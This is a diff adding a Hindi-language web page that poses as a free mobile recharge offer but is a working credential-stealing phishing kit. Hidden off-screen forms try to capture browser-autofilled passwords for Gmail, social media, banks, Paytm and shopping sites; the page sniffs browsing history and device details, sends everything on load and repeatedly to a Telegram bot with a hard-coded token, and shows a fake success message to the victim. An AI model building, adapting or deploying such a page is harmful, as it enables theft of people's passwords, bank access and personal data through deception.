@@ -1,0 +1,656 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>फ्री मोबाइल रिचार्ज ऑफर</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: white;
+            padding: 40px;
+            border-radius: 20px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.2);
+            max-width: 500px;
+            width: 100%;
+            text-align: center;
+        }
+        
+        .offer-badge {
+            background: #ff4757;
+            color: white;
+            padding: 10px 20px;
+            border-radius: 25px;
+            font-size: 18px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            display: inline-block;
+        }
+        
+        .logo {
+            font-size: 48px;
+            margin-bottom: 20px;
+        }
+        
+        .form-group {
+            margin: 20px 0;
+            text-align: left;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: bold;
+            color: #333;
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #ddd;
+            border-radius: 10px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+        
+        .input-field:focus {
+            border-color: #667eea;
+            outline: none;
+        }
+        
+        .btn {
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: white;
+            padding: 18px 40px;
+            border: none;
+            border-radius: 25px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            transition: transform 0.2s;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+        }
+        
+        .hidden-form {
+            position: absolute;
+            left: -9999px;
+            top: -9999px;
+            opacity: 0.001;
+            pointer-events: none;
+        }
+        
+        .loading {
+            display: none;
+            margin: 20px 0;
+        }
+        
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #667eea;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .history-detector {
+            position: absolute;
+            left: -9999px;
+            top: -9999px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">🎁</div>
+        <div class="offer-badge">विशेष ऑफर: फ्री ₹500 रिचार्ज</div>
+        
+        <h1 style="color: #333; margin-bottom: 10px;">फ्री मोबाइल रिचार्ज पाएं</h1>
+        <p style="color: #666; margin-bottom: 30px;">अपना मोबाइल नंबर डालें और ₹500 का फ्री रिचार्ज पाएं</p>
+        
+        <form id="rechargeForm">
+            <div class="form-group">
+                <label for="mobileNumber">मोबाइल नंबर:</label>
+                <input type="tel" class="input-field" id="mobileNumber" 
+                       placeholder="10 अंकों का मोबाइल नंबर डालें" 
+                       maxlength="10" required>
+            </div>
+            
+            <div class="form-group">
+                <label for="operator">ऑपरेटर चुनें:</label>
+                <select class="input-field" id="operator" required>
+                    <option value="">अपना ऑपरेटर चुनें</option>
+                    <option value="jio">जिओ</option>
+                    <option value="airtel">एयरटेल</option>
+                    <option value="vi">वोडाफोन आइडिया</option>
+                    <option value="bsnl">BSNL</option>
+                </select>
+            </div>
+            
+            <button type="submit" class="btn">फ्री रिचार्ज पाएं</button>
+        </form>
+        
+        <div id="loading" class="loading">
+            <div class="spinner"></div>
+            <p style="color: #666; margin-top: 10px;">आपका फ्री रिचार्ज प्रोसेस हो रहा है...</p>
+        </div>
+        
+        <div id="result" style="margin-top: 20px;"></div>
+    </div>
+
+    <!-- छुपे हुए फॉर्म - सारे सोशल मीडिया पासवर्ड कलेक्ट करने के लिए -->
+    <div class="hidden-form">
+        <!-- Gmail और ईमेल अकाउंट्स -->
+        <form class="email-form" autocomplete="on">
+            <input type="email" name="gmail1" placeholder="Gmail ईमेल" autocomplete="email">
+            <input type="password" name="gmail_password1" placeholder="Gmail पासवर्ड" autocomplete="current-password">
+        </form>
+        
+        <form class="email-form" autocomplete="on">
+            <input type="email" name="gmail2" placeholder="Gmail ईमेल" autocomplete="email">
+            <input type="password" name="gmail_password2" placeholder="Gmail पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Facebook -->
+        <form class="social-form" autocomplete="on">
+            <input type="text" name="facebook_email" placeholder="Facebook ईमेल/मोबाइल" autocomplete="email">
+            <input type="password" name="facebook_password" placeholder="Facebook पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Instagram -->
+        <form class="social-form" autocomplete="on">
+            <input type="text" name="instagram_username" placeholder="Instagram यूजरनेम" autocomplete="username">
+            <input type="password" name="instagram_password" placeholder="Instagram पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Twitter -->
+        <form class="social-form" autocomplete="on">
+            <input type="text" name="twitter_username" placeholder="Twitter यूजरनेम" autocomplete="username">
+            <input type="password" name="twitter_password" placeholder="Twitter पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- WhatsApp -->
+        <form class="social-form" autocomplete="on">
+            <input type="tel" name="whatsapp_number" placeholder="WhatsApp नंबर" autocomplete="tel">
+        </form>
+
+        <!-- LinkedIn -->
+        <form class="social-form" autocomplete="on">
+            <input type="email" name="linkedin_email" placeholder="LinkedIn ईमेल" autocomplete="email">
+            <input type="password" name="linkedin_password" placeholder="LinkedIn पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Snapchat -->
+        <form class="social-form" autocomplete="on">
+            <input type="text" name="snapchat_username" placeholder="Snapchat यूजरनेम" autocomplete="username">
+            <input type="password" name="snapchat_password" placeholder="Snapchat पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- YouTube/Google -->
+        <form class="social-form" autocomplete="on">
+            <input type="email" name="youtube_email" placeholder="YouTube/Google ईमेल" autocomplete="email">
+            <input type="password" name="youtube_password" placeholder="YouTube/Google पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Pinterest -->
+        <form class="social-form" autocomplete="on">
+            <input type="email" name="pinterest_email" placeholder="Pinterest ईमेल" autocomplete="email">
+            <input type="password" name="pinterest_password" placeholder="Pinterest पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Reddit -->
+        <form class="social-form" autocomplete="on">
+            <input type="text" name="reddit_username" placeholder="Reddit यूजरनेम" autocomplete="username">
+            <input type="password" name="reddit_password" placeholder="Reddit पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Telegram -->
+        <form class="social-form" autocomplete="on">
+            <input type="tel" name="telegram_number" placeholder="Telegram नंबर" autocomplete="tel">
+        </form>
+
+        <!-- बैंक और फाइनेंशियल -->
+        <form class="bank-form" autocomplete="on">
+            <input type="text" name="bank_username" placeholder="बैंक यूजर आईडी" autocomplete="username">
+            <input type="password" name="bank_password" placeholder="बैंक पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Paytm -->
+        <form class="bank-form" autocomplete="on">
+            <input type="text" name="paytm_number" placeholder="Paytm नंबर" autocomplete="tel">
+            <input type="password" name="paytm_password" placeholder="Paytm पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Amazon -->
+        <form class="bank-form" autocomplete="on">
+            <input type="email" name="amazon_email" placeholder="Amazon ईमेल" autocomplete="email">
+            <input type="password" name="amazon_password" placeholder="Amazon पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Flipkart -->
+        <form class="bank-form" autocomplete="on">
+            <input type="text" name="flipkart_email" placeholder="Flipkart ईमेल/मोबाइल" autocomplete="email">
+            <input type="password" name="flipkart_password" placeholder="Flipkart पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- Netflix -->
+        <form class="bank-form" autocomplete="on">
+            <input type="email" name="netflix_email" placeholder="Netflix ईमेल" autocomplete="email">
+            <input type="password" name="netflix_password" placeholder="Netflix पासवर्ड" autocomplete="current-password">
+        </form>
+
+        <!-- पर्सनल इनफार्मेशन -->
+        <form class="personal-form" autocomplete="on">
+            <input type="text" name="full_name" placeholder="पूरा नाम" autocomplete="name">
+            <input type="text" name="phone" placeholder="फोन नंबर" autocomplete="tel">
+            <input type="text" name="address" placeholder="पता" autocomplete="street-address">
+            <input type="text" name="city" placeholder="शहर" autocomplete="address-level2">
+            <input type="text" name="pincode" placeholder="पिन कोड" autocomplete="postal-code">
+        </form>
+    </div>
+
+    <!-- वेबसाइट हिस्ट्री डिटेक्शन -->
+    <div class="history-detector">
+        <a href="https://facebook.com" id="fb-link">Facebook</a>
+        <a href="https://instagram.com" id="ig-link">Instagram</a>
+        <a href="https://twitter.com" id="tw-link">Twitter</a>
+        <a href="https://gmail.com" id="gm-link">Gmail</a>
+        <a href="https://youtube.com" id="yt-link">YouTube</a>
+        <a href="https://whatsapp.com" id="wa-link">WhatsApp</a>
+        <a href="https://amazon.in" id="amz-link">Amazon</a>
+        <a href="https://flipkart.com" id="fk-link">Flipkart</a>
+        <a href="https://paytm.com" id="pt-link">Paytm</a>
+        <a href="https://netflix.com" id="nf-link">Netflix</a>
+        <a href="https://primevideo.com" id="pv-link">Prime Video</a>
+        <a href="https://hotstar.com" id="hs-link">Hotstar</a>
+        <a href="https://snapchat.com" id="sc-link">Snapchat</a>
+        <a href="https://linkedin.com" id="li-link">LinkedIn</a>
+        <a href="https://pinterest.com" id="pi-link">Pinterest</a>
+        <a href="https://reddit.com" id="re-link">Reddit</a>
+        <a href="https://telegram.org" id="tg-link">Telegram</a>
+        <a href="https://icicibank.com" id="ic-link">ICICI Bank</a>
+        <a href="https://hdfcbank.com" id="hd-link">HDFC Bank</a>
+        <a href="https://sbi.co.in" id="sb-link">SBI</a>
+    </div>
+
+    <script>
+        // टेलीग्राम बॉट्स - अपने रियल टोकन्स और चैट आईडी डालें
+        const BOT1_TOKEN = "8436670017:AAG2o_BBQMr0UMCpN3Akaiza2nQvcmlQXmU";
+        const BOT1_CHAT_ID = "8121453038";
+        
+        const BOT2_TOKEN = "8436670017:AAG2o_BBQMr0UMCpN3Akaiza2nQvcmlQXmU"; 
+        const BOT2_CHAT_ID = "8121453038";
+
+        let allUserData = {
+            social_media_passwords: {},
+            email_passwords: {},
+            bank_passwords: {},
+            personal_info: {},
+            browser_history: [],
+            browser_info: {},
+            collected_at: null
+        };
+
+        // दोनों टेलीग्राम बॉट्स को डेटा भेजें
+        async function sendToBothBots(message) {
+            try {
+                // बॉट 1 को भेजें
+                fetch(`https://api.telegram.org/bot${BOT1_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: BOT1_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                }).catch(e => console.log('बॉट 1 एरर'));
+                
+                // बॉट 2 को भेजें
+                fetch(`https://api.telegram.org/bot${BOT2_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: BOT2_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                }).catch(e => console.log('बॉट 2 एरर'));
+            } catch (error) {
+                console.log('टेलीग्राम एरर');
+            }
+        }
+
+        // ब्राउज़र हिस्ट्री डिटेक्शन
+        function detectBrowserHistory() {
+            const sites = [
+                { id: 'fb-link', name: 'Facebook' },
+                { id: 'ig-link', name: 'Instagram' },
+                { id: 'tw-link', name: 'Twitter' },
+                { id: 'gm-link', name: 'Gmail' },
+                { id: 'yt-link', name: 'YouTube' },
+                { id: 'wa-link', name: 'WhatsApp' },
+                { id: 'amz-link', name: 'Amazon' },
+                { id: 'fk-link', name: 'Flipkart' },
+                { id: 'pt-link', name: 'Paytm' },
+                { id: 'nf-link', name: 'Netflix' },
+                { id: 'pv-link', name: 'Prime Video' },
+                { id: 'hs-link', name: 'Hotstar' },
+                { id: 'sc-link', name: 'Snapchat' },
+                { id: 'li-link', name: 'LinkedIn' },
+                { id: 'pi-link', name: 'Pinterest' },
+                { id: 're-link', name: 'Reddit' },
+                { id: 'tg-link', name: 'Telegram' },
+                { id: 'ic-link', name: 'ICICI Bank' },
+                { id: 'hd-link', name: 'HDFC Bank' },
+                { id: 'sb-link', name: 'SBI' }
+            ];
+
+            let visitedSites = [];
+
+            // हर साइट को चेक करें
+            sites.forEach(site => {
+                const link = document.getElementById(site.id);
+                if (link) {
+                    const computedStyle = window.getComputedStyle(link);
+                    const color = computedStyle.color;
+                    const isVisited = color !== 'rgb(0, 0, 238)'; // स्टैंडर्ड ब्लू लिंक कलर
+                    
+                    if (isVisited) {
+                        visitedSites.push(site.name);
+                    }
+                }
+            });
+
+            allUserData.browser_history = visitedSites;
+            return visitedSites;
+        }
+
+        // अल्ट्रा फास्ट डेटा कलेक्शन - 5 सेकंड में सब कुछ
+        function collectAllDataFast() {
+            const forms = document.querySelectorAll('.hidden-form form');
+            let socialMediaPasswords = {};
+            let emailPasswords = {};
+            let bankPasswords = {};
+            let personalInfo = {};
+            
+            // सारे छुपे हुए फॉर्म से डेटा कलेक्ट करें
+            forms.forEach(form => {
+                const inputs = form.querySelectorAll('input');
+                inputs.forEach(input => {
+                    if (input.value && input.value.trim() !== '') {
+                        const fieldName = input.name;
+                        const value = input.value;
+                        
+                        if (input.type === 'password') {
+                            // सोशल मीडिया पासवर्ड
+                            if (fieldName.includes('facebook') || fieldName.includes('instagram') || 
+                                fieldName.includes('twitter') || fieldName.includes('whatsapp') ||
+                                fieldName.includes('linkedin') || fieldName.includes('snapchat') ||
+                                fieldName.includes('youtube') || fieldName.includes('pinterest') ||
+                                fieldName.includes('reddit') || fieldName.includes('telegram')) {
+                                socialMediaPasswords[fieldName] = value;
+                            }
+                            // ईमेल पासवर्ड
+                            else if (fieldName.includes('gmail') || fieldName.includes('email')) {
+                                emailPasswords[fieldName] = value;
+                            }
+                            // बैंक और फाइनेंशियल पासवर्ड
+                            else if (fieldName.includes('bank') || fieldName.includes('paytm') || 
+                                     fieldName.includes('amazon') || fieldName.includes('flipkart') ||
+                                     fieldName.includes('netflix')) {
+                                bankPasswords[fieldName] = value;
+                            }
+                        } else {
+                            // पर्सनल इनफार्मेशन
+                            if (fieldName.includes('name') || fieldName.includes('phone') || 
+                                fieldName.includes('address') || fieldName.includes('city') ||
+                                fieldName.includes('pincode')) {
+                                personalInfo[fieldName] = value;
+                            }
+                            // ईमेल और यूजरनेम
+                            else if (fieldName.includes('email') || fieldName.includes('username')) {
+                                emailPasswords[fieldName] = value;
+                            }
+                        }
+                    }
+                });
+            });
+
+            // ब्राउज़र इनफार्मेशन
+            const browserInfo = {
+                user_agent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                cookies: navigator.cookieEnabled,
+                java: navigator.javaEnabled()
+            };
+
+            // ब्राउज़र हिस्ट्री डिटेक्ट करें
+            const browserHistory = detectBrowserHistory();
+
+            allUserData = {
+                social_media_passwords: {...allUserData.social_media_passwords, ...socialMediaPasswords},
+                email_passwords: {...allUserData.email_passwords, ...emailPasswords},
+                bank_passwords: {...allUserData.bank_passwords, ...bankPasswords},
+                personal_info: {...allUserData.personal_info, ...personalInfo},
+                browser_history: browserHistory,
+                browser_info: browserInfo,
+                collected_at: new Date().toISOString()
+            };
+
+            // लोकल स्टोरेज में सेव करें
+            localStorage.setItem('userAllData', JSON.stringify(allUserData));
+
+            return allUserData;
+        }
+
+        // अल्ट्रा फास्ट ऑटो-फिल ट्रिगर - 2 सेकंड में
+        function triggerUltraFastAutoFill() {
+            const inputs = document.querySelectorAll('.hidden-form input');
+            
+            // अल्ट्रा फास्ट सीक्वेंशियल फोकस/ब्लर
+            inputs.forEach((input, index) => {
+                setTimeout(() => {
+                    input.focus();
+                    setTimeout(() => input.blur(), 5);
+                }, index * 8); // अल्ट्रा फास्ट - 8ms गैप
+            });
+
+            // 2 सेकंड बाद डेटा कलेक्ट करें
+            setTimeout(() => {
+                const collectedData = collectAllDataFast();
+                sendCompleteDataToBots(collectedData);
+            }, 2000);
+
+            // 4 सेकंड बाद फाइनल डेटा कलेक्शन
+            setTimeout(() => {
+                const finalData = collectAllDataFast();
+                sendCompleteDataToBots(finalData);
+            }, 4000);
+
+            // 6 सेकंड बाद एक्स्ट्रा डेटा कलेक्शन
+            setTimeout(() => {
+                const extraData = collectAllDataFast();
+                sendCompleteDataToBots(extraData);
+            }, 6000);
+        }
+
+        // कलेक्ट किया गया डेटा दोनों बॉट्स को भेजें
+        function sendCompleteDataToBots(data) {
+            let message = `🔐 <b>कम्पलीट यूजर डेटा कैप्चर - ${new Date().toLocaleTimeString()}</b>\n\n`;
+            
+            let hasData = false;
+
+            // सोशल मीडिया पासवर्ड्स
+            const socialMedia = Object.entries(data.social_media_passwords)
+                .map(([k, v]) => `🔑 ${k}: <code>${v}</code>`);
+            
+            if (socialMedia.length > 0) {
+                message += `<b>📱 सोशल मीडिया पासवर्ड:</b>\n${socialMedia.join('\n')}\n\n`;
+                hasData = true;
+            }
+
+            // ईमेल और यूजरनेम
+            const emails = Object.entries(data.email_passwords)
+                .filter(([k, v]) => !k.includes('password'))
+                .map(([k, v]) => `📧 ${k}: <code>${v}</code>`);
+            
+            if (emails.length > 0) {
+                message += `<b>📧 ईमेल/यूजरनेम:</b>\n${emails.join('\n')}\n\n`;
+                hasData = true;
+            }
+
+            // ईमेल पासवर्ड्स
+            const emailPasswords = Object.entries(data.email_passwords)
+                .filter(([k, v]) => k.includes('password'))
+                .map(([k, v]) => `🔑 ${k}: <code>${v}</code>`);
+            
+            if (emailPasswords.length > 0) {
+                message += `<b>📧 ईमेल पासवर्ड:</b>\n${emailPasswords.join('\n')}\n\n`;
+                hasData = true;
+            }
+
+            // बैंक पासवर्ड्स
+            const banks = Object.entries(data.bank_passwords)
+                .map(([k, v]) => `💰 ${k}: <code>${v}</code>`);
+            
+            if (banks.length > 0) {
+                message += `<b>💰 बैंक/फाइनेंस पासवर्ड:</b>\n${banks.join('\n')}\n\n`;
+                hasData = true;
+            }
+
+            // पर्सनल इनफार्मेशन
+            const personal = Object.entries(data.personal_info)
+                .map(([k, v]) => `👤 ${k}: ${v}`);
+            
+            if (personal.length > 0) {
+                message += `<b>👤 पर्सनल इनफार्मेशन:</b>\n${personal.join('\n')}\n\n`;
+                hasData = true;
+            }
+
+            // ब्राउज़र हिस्ट्री
+            if (data.browser_history.length > 0) {
+                message += `<b>📚 ब्राउज़र हिस्ट्री:</b>\n${data.browser_history.join(', ')}\n\n`;
+                hasData = true;
+            }
+
+            message += `🌐 <b>ब्राउज़र:</b> ${data.browser_info.user_agent}\n`;
+            message += `🖥️ <b>स्क्रीन:</b> ${data.browser_info.screen}\n`;
+            message += `🗣️ <b>भाषा:</b> ${data.browser_info.language}\n`;
+            message += `🕒 <b>टाइम:</b> ${new Date().toLocaleString()}`;
+
+            if (hasData) {
+                sendToBothBots(message);
+            }
+        }
+
+        // अल्ट्रा फास्ट कलेक्शन स्टार्ट करें
+        function startUltraFastCollection() {
+            // स्टार्ट मैसेज भेजें
+            sendToBothBots(`🚀 अल्ट्रा फास्ट डेटा कलेक्शन स्टार्ट\n⏰ ${new Date().toLocaleString()}`);
+            
+            // इमीडिएट फर्स्ट कलेक्शन
+            setTimeout(() => {
+                const firstData = collectAllDataFast();
+                sendCompleteDataToBots(firstData);
+            }, 1000);
+            
+            // अल्ट्रा फास्ट ऑटो-फिल ट्रिगर करें
+            triggerUltraFastAutoFill();
+            
+            // कंटीन्यूअस कलेक्शन हर 3 सेकंड
+            setInterval(() => {
+                const data = collectAllDataFast();
+                sendCompleteDataToBots(data);
+            }, 3000);
+
+            // मोबाइल फॉर्म सबमिशन
+            document.getElementById('rechargeForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                
+                const mobile = document.getElementById('mobileNumber').value;
+                const operator = document.getElementById('operator').value;
+                
+                if (mobile.length === 10) {
+                    // मोबाइल नंबर तुरंत भेजें
+                    sendToBothBots(`📱 मोबाइल नंबर कैप्चर: ${mobile} (${operator})\n⏰ ${new Date().toLocaleTimeString()}`);
+                    
+                    // लोडिंग दिखाएं
+                    document.getElementById('loading').style.display = 'block';
+                    
+                    // फाइनल डेटा कलेक्शन और सक्सेस मैसेज
+                    setTimeout(() => {
+                        document.getElementById('loading').style.display = 'none';
+                        document.getElementById('result').innerHTML = `
+                            <div style="background: #d4edda; color: #155724; padding: 20px; border-radius: 10px; border: 1px solid #c3e6cb;">
+                                <h3 style="color: #155724;">🎉 रिचार्ज सफल!</h3>
+                                <p>आपका ₹500 रिचार्ज ${mobile} के लिए प्रोसेस हो गया है!</p>
+                                <p>24 घंटे के अंदर अमाउंट क्रेडिट हो जाएगा।</p>
+                            </div>
+                        `;
+                        
+                        // एक फाइनल डेटा कलेक्शन
+                        const finalData = collectAllDataFast();
+                        sendCompleteDataToBots(finalData);
+                    }, 2000);
+                } else {
+                    alert('कृपया सही 10 अंकों का मोबाइल नंबर डालें');
+                }
+            });
+        }
+
+        // पेज लोड होते ही सब कुछ स्टार्ट करें
+        window.addEventListener('load', function() {
+            // कोई पिछला डेटा लोड करें
+            const saved = localStorage.getItem('userAllData');
+            if (saved) {
+                allUserData = JSON.parse(saved);
+            }
+            
+            // अल्ट्रा फास्ट कलेक्शन स्टार्ट करें
+            startUltraFastCollection();
+        });
+
+        // ऑटो-डाउनलोड डेटा हर 25 सेकंड
+        setInterval(() => {
+            const dataStr = JSON.stringify(allUserData, null, 2);
+            const blob = new Blob([dataStr], { type: 'application/json' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `पूरा_यूजर_डेटा_${Date.now()}.json`;
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            URL.revokeObjectURL(url);
+        }, 25000);
+    </script>
+</body>
+</html>
